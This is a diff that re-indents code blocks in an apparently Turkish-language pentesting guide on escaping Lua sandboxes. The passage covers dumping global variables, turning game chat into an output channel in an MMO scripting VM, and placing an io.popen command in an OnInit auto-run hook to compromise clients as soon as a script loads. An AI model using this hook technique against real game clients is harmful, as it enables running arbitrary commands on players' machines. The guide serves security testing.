@@ -16,27 +16,27 @@ Temel fikirler:
 ```lua
 -- Minimal _G dumper for any Lua sandbox with some output primitive `out`
 local function dump_globals(out)
-out("=== DUMPING _G ===")
-for k, v in pairs(_G) do
-out(tostring(k) .. " = " .. tostring(v))
-end
+  out("=== DUMPING _G ===")
+  for k, v in pairs(_G) do
+    out(tostring(k) .. " = " .. tostring(v))
+  end
 end
 ```
 - print() mevcut değilse, in-VM kanallarını yeniden kullanın. Bir MMO housing script VM'inde chat output yalnızca bir sound çağrısından sonra çalışıyordu; aşağıdaki yöntem güvenilir bir output function oluşturur:<sup>[[1]](#references)</sup>
 ```lua
 -- Build an output channel using in-game primitives
 local function ButlerOut(label)
--- Some engines require enabling an audio channel before speaking
-H.PlaySound(0, "r[1]") -- quirk: required before H.Say()
-return function(msg)
-H.Say(label or 1, msg)
-end
+  -- Some engines require enabling an audio channel before speaking
+  H.PlaySound(0, "r[1]") -- quirk: required before H.Say()
+  return function(msg)
+    H.Say(label or 1, msg)
+  end
 end
 
 function OnMenu(menuNum)
-if menuNum ~= 3 then return end
-local out = ButlerOut(1)
-dump_globals(out)
+  if menuNum ~= 3 then return end
+  local out = ButlerOut(1)
+  dump_globals(out)
 end
 ```
 Bu deseni hedefinize genelleyin: string kabul eden herhangi bir textbox, toast, logger veya UI callback'i reconnaissance için stdout işlevi görebilir.
@@ -62,7 +62,7 @@ Notlar:
 Host application client'lara script gönderiyorsa ve VM auto-run hooks'larını (ör. OnInit/OnLoad/OnEnter) açığa çıkarıyorsa, script yüklenir yüklenmez drive-by compromise gerçekleştirmek için payload'ınızı buraya yerleştirin:<sup>[[1]](#references)</sup>
 ```lua
 function OnInit()
-io.popen("calc.exe") -- or any command
+  io.popen("calc.exe") -- or any command
 end
 ```
 Herhangi bir eşdeğer callback (OnLoad, OnEnter vb.), script'ler istemciye otomatik olarak iletilip çalıştırıldığında bu tekniği genelleştirir.
